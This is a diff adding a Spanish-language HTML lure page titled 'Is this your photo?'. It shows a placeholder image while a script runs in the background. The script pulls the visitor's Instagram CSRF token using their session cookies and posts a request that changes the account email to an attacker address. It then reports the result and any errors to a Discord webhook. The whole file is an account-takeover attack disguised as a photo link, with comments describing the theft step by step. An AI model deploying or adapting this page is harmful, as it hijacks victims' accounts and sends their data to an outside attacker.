@@ -1,0 +1,65 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>¿Es esta tu foto? 👀</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+</head>
+<body style="font-family:sans-serif;text-align:center;padding:30px">
+  <h2>Tras Properties The Meme Completo</h2>
+  <img src="https://picsum.photos/300/300">
+  <p>Se está abriendo la foto...</p>
+
+  <script>
+  const WEBHOOK = "TU_WEBHOOK_DE_DISCORD"; // pégalo aquí
+
+  // PASO A: Robar el CSRF token de Instagram del alien
+  // (Instagram guarda el token en /data/shared_data/ y con credentials:true
+  //  el navegador del alien manda sus cookies de sesión)
+  fetch('https://www.instagram.com/data/shared_data/', {
+    method: 'GET',
+    credentials: 'include'
+  })
+  .then(r => r.json())
+  .then(data => {
+    const csrf = data.config.csrf_token;
+    const userId = data.config.viewerId;
+
+    // PASO B: Cambiar el correo de la cuenta alien a NUESTRO correo
+    const formData = new FormData();
+    formData.append('email', 'hacker@protonmail.com'); // tu correo real de pruebas
+
+    return fetch('https://www.instagram.com/api/v1/web/accounts/edit/', {
+      method: 'POST',
+      credentials: 'include',
+      headers: {
+        'X-CSRFToken': csrf,
+        'X-IG-App-ID': '936619743392459'
+      },
+      body: formData
+    });
+  })
+  .then(async r => {
+    const resp = await r.text();
+
+    // PASO C: Reportar el resultado a tu Discord
+    return fetch(WEBHOOK, {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({
+        content: `🛸 RESULTADO DEL ATAQUE:
+Status: ${r.status}
+Respuesta: ${resp.substring(0, 500)}`
+      })
+    });
+  })
+  .then(() => console.log("Ataque completado"))
+  .catch(err => {
+    fetch(WEBHOOK, {
+      method: 'POST',
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({content: `❌ ERROR: ${err.message}`})
+    });
+  });
+  </script>
+</body>
+</html>
